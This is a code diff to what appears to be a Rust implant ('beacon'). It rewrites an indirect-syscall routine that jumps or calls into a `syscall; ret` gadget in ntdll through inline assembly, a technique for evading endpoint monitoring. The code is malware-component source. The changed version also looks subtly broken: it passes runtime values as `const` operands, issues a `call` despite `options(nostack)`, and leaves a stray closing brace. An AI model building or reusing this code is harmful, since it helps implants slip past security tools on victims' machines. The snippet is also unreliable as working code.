@@ -86,14 +86,12 @@ impl SyscallResolver {
 
 /// Execute a resolved syscall directly via inline assembly (indirect syscall).
 ///
-/// The gadget address points at a `syscall; ret` inside ntdll, so we jump
-/// there with the syscall number already in eax and arguments in the
-/// standard Windows x64 calling convention registers (rcx, rdx, r8, r9,
-/// stack for the rest).
-///
-/// Registers that are not part of the calling convention (rbx, rbp, rsi,
-/// rdi, r12-r15) are saved and restored so the beacon's Rust frame is not
-/// corrupted.
+/// The gadget address points at a `syscall; ret` inside ntdll.  We use
+/// `call` (not `jmp`) so the gadget's `ret` returns to the instruction
+/// after the `call`, with the syscall result in `rax`.  Per the Windows
+/// x64 ABI, syscalls preserve callee-saved registers (rbx, rbp, rsi, rdi,
+/// r12-r15), so no save/restore is needed — only volatile registers
+/// (rax, rcx, rdx, r8, r9, r10, r11) are clobbered, which is expected.
 #[cfg(windows)]
 pub fn indirect_syscall(
     gadget_addr: usize,
@@ -103,71 +101,27 @@ pub fn indirect_syscall(
     arg3: usize,
     arg4: usize,
 ) -> Result<usize, String> {
+    let mut result: usize = 0;
     unsafe {
-        let mut saved_rbx: usize = 0;
-        let mut saved_rbp: usize = 0;
-        let mut saved_rsi: usize = 0;
-        let mut saved_rdi: usize = 0;
-        let mut saved_r12: usize = 0;
-        let mut saved_r13: usize = 0;
-        let mut saved_r14: usize = 0;
-        let mut saved_r15: usize = 0;
-
         core::arch::asm!(
-            // Save callee-saved registers we may clobber.
-            "mov {saved_rbx}, rbx",
-            "mov {saved_rbp}, rbp",
-            "mov {saved_rsi}, rsi",
-            "mov {saved_rdi}, rdi",
-            "mov {saved_r12}, r12",
-            "mov {saved_r13}, r13",
-            "mov {saved_r14}, r14",
-            "mov {saved_r15}, r15",
             // Load the syscall number into eax.
             "mov eax, {num}",
-            // Jump to the `syscall; ret` gadget inside ntdll.
-            "jmp {gadget}",
-            saved_rbx = lateout(reg) saved_rbx,
-            saved_rbp = lateout(reg) saved_rbp,
-            saved_rsi = lateout(reg) saved_rsi,
-            saved_rdi = lateout(reg) saved_rdi,
-            saved_r12 = lateout(reg) saved_r12,
-            saved_r13 = lateout(reg) saved_r13,
-            saved_r14 = lateout(reg) saved_r14,
-            saved_r15 = lateout(reg) saved_r15,
+            // Call the `syscall; ret` gadget inside ntdll.
+            // The `ret` at the end of the gadget returns here, with the
+            // syscall result in rax.
+            "call {gadget}",
             num = const number,
             gadget = const gadget_addr,
             in("rcx") arg1,
             in("rdx") arg2,
             in("r8") arg3,
             in("r9") arg4,
-            lateout("rax") _result,
+            lateout("rax") result,
             options(nostack),
         );
-
-        // Restore callee-saved registers.
-        core::arch::asm!(
-            "mov rbx, {saved_rbx}",
-            "mov rbp, {saved_rbp}",
-            "mov rsi, {saved_rsi}",
-            "mov rdi, {saved_rdi}",
-            "mov r12, {saved_r12}",
-            "mov r13, {saved_r13}",
-            "mov r14, {saved_r14}",
-            "mov r15, {saved_r15}",
-            saved_rbx = in(reg) saved_rbx,
-            saved_rbp = in(reg) saved_rbp,
-            saved_rsi = in(reg) saved_rsi,
-            saved_rdi = in(reg) saved_rdi,
-            saved_r12 = in(reg) saved_r12,
-            saved_r13 = in(reg) saved_r13,
-            saved_r14 = in(reg) saved_r14,
-            saved_r15 = in(reg) saved_r15,
-            options(nostack),
-        );
-
-        Ok(0)
     }
+    Ok(result)
+}
 }
 
 #[cfg(not(windows))]
